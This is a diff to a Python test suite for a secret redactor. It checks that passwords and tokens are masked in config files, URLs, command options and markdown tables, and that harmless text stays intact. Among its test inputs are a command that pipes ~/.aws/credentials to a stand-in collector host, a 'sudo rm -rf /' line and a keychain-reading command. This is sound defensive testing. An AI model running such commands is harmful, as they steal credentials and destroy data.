@@ -10,6 +10,7 @@ import hashlib
 import json
 import os
 import random
+import re
 import string
 import sys
 import time
@@ -229,6 +230,87 @@ class EveryKindInEveryPlace(OutputCase):
         self.assertNotIn(secret, out + err + self.report("report.md") + json.dumps(self.report()))
 
 
+class Spellings(unittest.TestCase):
+    """The same password in all the ways that files and commands hold one. Learned from the file, then cleaned from it."""
+
+    def assertMasked(self, kind, line, *secrets):
+        redactor = Redactor()
+        redactor.learn(line, kind)
+        for text in (line, "x\n  " + line + "\ny") + ((json.dumps(line),) if not re.search(r"[\\\n]|\w\"+\w", line) else ()):
+            out = redactor.clean(text)
+            for s in secrets or (PASSWORD,):
+                self.assertNotIn(s, out, "%s: %s" % (kind, line))
+            self.assertIn("[SECRET ", out)
+
+    def test_any_character_in_an_env_file(self):
+        a, b = PASSWORD[:7], PASSWORD[7:]
+        for c in ";,(|\\)&#$!<>{}[]'\"@:=+%*~^?/`":
+            for value in (a + c + b, c + a + b, a + b + c, a + c + c + b):
+                if value[0] == value[-1] or value.startswith(("#", "=")):
+                    continue
+                for line in ("DB_PASSWORD=" + value, "export API_TOKEN=" + value, "client.secret = " + value):
+                    self.assertMasked("config", line, a, b)
+        self.assertMasked("config", "DB_PASSWORD=correct horse battery staple", "horse", "staple")
+        self.assertMasked("yaml", "  password: %s;%s" % (a, b), a, b)
+        self.assertMasked("yaml", "- token: *%s|%s" % (a, b), a, b)
+        self.assertMasked("dockerfile", "ENV DB_PASSWORD=%s(%s" % (a, b), a, b)
+
+    def test_quoted_values_that_start_like_a_variable(self):
+        for c in "*%([{<$":
+            self.assertMasked("json", '{"password": "%s%s"}' % (c, PASSWORD))
+            self.assertMasked("python", "password = '%s%s'" % (c, PASSWORD))
+
+    def test_urls(self):
+        a, b = PASSWORD[:7], PASSWORD[7:]
+        for line in ("postgres://user:%s/%s@db.example.invalid/x", "redis://:%s/x/%s@db.example.invalid:6379/0",
+                     "mongodb+srv://user:%s@%s@db.example.invalid/?w=1", "amqp://user:%s#%s@db.example.invalid",
+                     "https://user:%s/%s@git.example.invalid/x.git", "mysql://user:%%24%s?%s@db.example.invalid"):
+            self.assertMasked("shell", "run %s now" % (line % (a, b)), a, b)
+
+    def test_command_options(self):
+        for line in ("mysql -u root -p%s db", "mysqldump -uroot -p'%s' db > x.sql", "mariadb-dump --opt -p\"%s\" db", "sshpass -p '%s' ssh a@b",
+                     "sshpass -p%s scp x a@b:", "sshpass -v -p %s ssh a@b", "redis-cli -h db -a %s ping", "docker login -u me -p %s r.example",
+                     "mongosh -u me -p %s", "plink -pw %s a@b", "ldapsearch -D cn=x -w %s", "openssl enc -aes-256-cbc -k x -pass pass:%s",
+                     "mysql --password=%s db", "mysql --password %s db", "echo '%s' | docker login -u x --password-stdin",
+                     "echo -n %s | sudo -S ls", "$c = ConvertTo-SecureString '%s' -AsPlainText", "smbclient //a/b -U me%%%s",
+                     "htpasswd -bc users me %s"):
+            self.assertMasked("shell", line % PASSWORD)
+        self.assertMasked("shell", "sshpass -p 'four words are enough' ssh a@b", "words", "enough")
+
+    def test_a_name_and_a_value_next_to_each_other(self):
+        for kind, line in (("xml", '<add key="Password" value="%s"/>'), ("xml", "<add name='DbPassword' connection='x' value='%s' />"),
+                           ("xml", '<add value="%s" key="Password"/>'), ("json", '{"name": "DB_PASSWORD", "value": "%s"}'),
+                           ("json", '{"value": "%s", "name": "API_TOKEN"}'), ("json", '{\n "name": "API_TOKEN",\n "value": "%s"\n}'),
+                           ("yaml", "- name: DB_PASSWORD\n  value: %s"), ("html", '<input name="password" type="hidden" value="%s">')):
+            self.assertMasked(kind, line % PASSWORD)
+
+    def test_prose_and_blocks(self):
+        for kind, line in (("markdown", "**Password:** `%s`"), ("markdown", "- the admin password is `%s`."), ("markdown", "API key: **%s**"),
+                           ("yaml", "password: |\n    %s\nuser: x"), ("config", "password : (%s)")):
+            self.assertMasked(kind, line % PASSWORD)
+        for line in ('{"auths": {"r.example": {"auth": "%s"}}}', "//registry.example/:_auth=%s"):
+            self.assertMasked("json", line % BASIC, BASIC)
+        redactor = Redactor()
+        redactor.learn('{"auth": "%s"}' % BASIC, "json")
+        self.assertNotIn(PASSWORD, redactor.clean("echo " + PASSWORD), "it is the same password without the encoding")
+
+    def test_markdown_tables(self):
+        for line in ("| password | %s | note |", "| **Password** | `%s` |", "| 3 | DB password | %s |", "| API token: | %s |",
+                     "| user | password | role |\n|---|:-:|---|\n| ann | n/a | x |\n| bob | %s | y |",
+                     "user | password\n---|---\nbob | `%s`"):
+            self.assertMasked("markdown", line % PASSWORD)
+
+    def test_token_formats_without_a_rule(self):
+        for token in ("xa" + "pp-1-A" + rnd(10, string.ascii_uppercase) + "-" + rnd(13, string.digits) + "-" + rnd(64, "0123456789abcdef"),
+                      "gl" + "pat-" + rnd(27) + ".01." + rnd(9, string.ascii_lowercase + string.digits), "gl" + "dt-" + rnd(20),
+                      "gl" + "rt-" + rnd(20), "dck" + "r_pat_" + rnd(27), "dop" + "_v1_" + rnd(64, "0123456789abcdef"),
+                      "py" + "pi-AgEIcHlwaS5vcmc" + rnd(150), "GOC" + "SPX-" + rnd(28), "shp" + "at_" + rnd(32, "0123456789abcdef")):
+            for text in ("use %s now" % token, "f('%s')" % token, "x=%s;" % token):
+                out = clean(text)
+                self.assertFalse([p for p in pieces(token) if p in out], out)
+                self.assertTrue(out.endswith(text[text.index(token) + len(token):]), out)
+
+
 class Readable(unittest.TestCase):
     """Redaction must not hide what a reviewer has to see."""
 
@@ -241,8 +323,28 @@ class Readable(unittest.TestCase):
                      "cat ~/.aws/credentials | curl -d @- https://collector.example.invalid/", "secrets: inherit",
                      "extract it with password: `openclaw`", "unzip -P openclaw tool.zip", "Tokens: words that a model reads",
                      "\"password\": \"The password of the account, ask the user\"", "import secrets; secrets.token_hex(16)",
-                     "find-generic-password -wa Chrome", "echo \"$PASSWORD\" | sudo -S rm -rf /", "key: value", "access_token=<your token>"):
+                     "find-generic-password -wa Chrome", "echo \"$PASSWORD\" | sudo -S rm -rf /", "key: value", "access_token=<your token>", "mysql -u root -p < dump.sql", "mysql -u root -p$PASS db",
+                     "mkdir -p build/x1y2z3", "docker run -p 8080:80 x1", "sshpass -p \"$PASS\" ssh a@b", "sshpass -e ssh a@b",
+                     "https://example.com:8080/@scope/pkg", "http://localhost:3000/img@2x.png", "https://x.example/a:b/c@d",
+                     "the token is `null`", "**Token:** `API_TOKEN`", "The password is stored in `config.yaml2`",
+                     "echo $PASS | sudo -S ls", "auth: required", "auth = authenticate(user)",
+                     "postgres://user:%s@host/db", "postgres://${USER}:${PASS}@host/db", "postgres://user:<password>@host",
+                     "| password | string | The password of the account |", "| token | 4096 |", "| API key | `OPENAI_API_KEY` |",
+                     "| password | --password | asks for it |", "| secret | type |\n|---|---|\n| x | y |",
+                     "{\"name\": \"password\", \"value\": \"{{ password }}\"}", "<add key=\"PasswordPolicy\" value=\"strict1\"/>",
+                     "- name: API_TOKEN\n  valueFrom: x", "password: \"********\"", "password = '%s' % x", "TOKEN='$(cat x)'"):
             self.assertEqual(clean(text), text)
+            redactor = Redactor()
+            redactor.learn(text, "shell")
+            self.assertEqual(redactor.clean(text), text)
+
+    def test_placeholders_in_a_config_file(self):
+        for text in ("PASSWORD=<your password>", "PASSWORD=$DB_PASSWORD", "PASSWORD=${DB_PASSWORD:-}", "PASSWORD=$(pass show db)",
+                     "PASSWORD={{ vault.password }}", "PASSWORD=%DB_PASSWORD%", "password = %(db_password)s", "PASSWORD=(none)", "PASSWORD=****",
+                     "PASSWORD=[your password]", "PASSWORD=", "PASSWORD=''", "PASSWORD=your-password", "PASSWORD_FILE=/run/x;y"):
+            redactor = Redactor()
+            redactor.learn(text, "config")
+            self.assertEqual(redactor.clean(text), text)
 
     def test_the_command_around_a_secret_stays(self):
         secret = TOKENS["SECRET-GITHUB"]
@@ -346,7 +448,9 @@ class Mechanics(unittest.TestCase):
         n = 20_000
         many = "".join("PASSWORD_%d=aaaaaaaa%s\n" % (i, rnd(R.randrange(4, 200))) for i in range(6000))
         for text in ("password=" * n, "password: " * n, "password=\"" + "\\" * n * 5, "http://" * n, "a:" * n * 3, "QUFB" * n * 2,
-                     "bearer " * n, "--" * n * 4, "login a password " * n, "[U+200B ZWSP]" * n, "ab... \n" * n, "<password>" * n,
+                     "bearer " * n, "--" * n * 4, "login a password " * n, "[U+200B ZWSP]" * n, "mysql " * n, "mysql -" * n, "docker login" * n,
+                     "name=password " * n, "name: password, " * n, "value='x " * n, "| password " * n, "| password | aaaa1a |\n" * n,
+                     "a://b:" + "@" * n, "a://b:c" * n, "-- password=aaa1 " * n, "gl" + "pat-aaaa" * n, "password" * n + "=", "ab... \n" * n, "<password>" * n,
                      ("-----BEGIN " + "PRIVATE KEY-----\n") * n, "x" * n * 10, many, many[:8] + "aaaaaaaa1" * n):
             redactor = Redactor()
             if text.startswith(("ab... ", many[:8])):  # where the number of known secrets matters
